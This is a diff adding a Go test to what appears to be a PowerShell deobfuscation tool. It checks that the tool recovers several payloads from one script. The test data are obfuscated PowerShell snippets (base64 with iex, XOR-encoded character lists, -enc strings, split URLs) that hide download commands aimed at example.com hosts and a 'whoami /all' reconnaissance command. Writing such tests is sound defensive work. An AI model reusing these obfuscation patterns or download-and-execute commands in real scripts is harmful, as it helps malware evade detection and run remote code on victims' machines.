@@ -740,3 +740,48 @@ func TestRunDecodedText(t *testing.T) {
 		t.Errorf("layers %s", layersOf(r))
 	}
 }
+
+// TestRunEveryPayload: the payload that is read first does not hide those that
+// other decoders read in the same script.
+func TestRunEveryPayload(t *testing.T) {
+	const a, b, c = "iwr http://a.example.com/a", "iwr http://b.example.com/b", "iwr http://c.example.com/c"
+	b64 := base64.StdEncoding.EncodeToString
+	variable := `$z='` + b64([]byte(a)) + `';try{iex([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($z)))}catch{};`
+	literal := `try{iex([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('` + b64([]byte(c)) + `')))}catch{};`
+	list := `function f{iex(-join((` + numbers(b, 7) + `)|%{[char]($_ -bxor 7)}))}`
+	for src, want := range map[string][]string{
+		variable + list:           {a, b},
+		literal + list:            {b, c},
+		variable + literal + list: {c, a, b},
+		`try{foo -enc ` + utf16Base64(a) + `}catch{};` + list:                                                     {a, b},
+		`$x='http://d.exam'+'ple.com/d';foo $x;` + variable + list:                                                {a, b, "http://d.example.com/d"},
+		variable + `function f{iex(-join((` + numbers(a, 7) + `)|%{[char]($_ -bxor 7)}))}`:                        {a}, // twice the same
+		variable + `function f{iex(-join((` + numbers("whoami /all", 7) + `)|%{[char]($_ -bxor 7)}))}`:            {a, "whoami /all"},
+		variable + `function f{iex(-join((` + numbers(`iex 'iwr http://b.example.com/b'`, 0) + `)|%{[char]$_}))}`: {a, b},
+	} {
+		r := Run(src, Options{})
+		var outputs []string
+		for _, l := range r.Layers {
+			if slices.Contains(outputs, l.Output) {
+				t.Errorf("Run(%q) has a layer twice\n%s", src, layersOf(r))
+			}
+			outputs = append(outputs, l.Output)
+		}
+		for _, w := range want {
+			if !strings.Contains(strings.Join(outputs, "\n"), w) {
+				t.Errorf("Run(%q)\n%s\nlacks %q", src, layersOf(r), w)
+			}
+		}
+		if want[0] == a && last(r) != a {
+			t.Errorf("Run(%q)\n%s\ndoes not end in %q", src, layersOf(r), a)
+		}
+		if r = Run(src, Options{MaxDepth: 1}); len(r.Layers) != 1 {
+			t.Errorf("Run(%q) with MaxDepth 1\n%s", src, layersOf(r))
+		}
+		for _, l := range Run(src, Options{MaxOutput: 20}).Layers {
+			if len(l.Output) > 20 {
+				t.Errorf("Run(%q) goes over MaxOutput with %q", src, l.Output)
+			}
+		}
+	}
+}
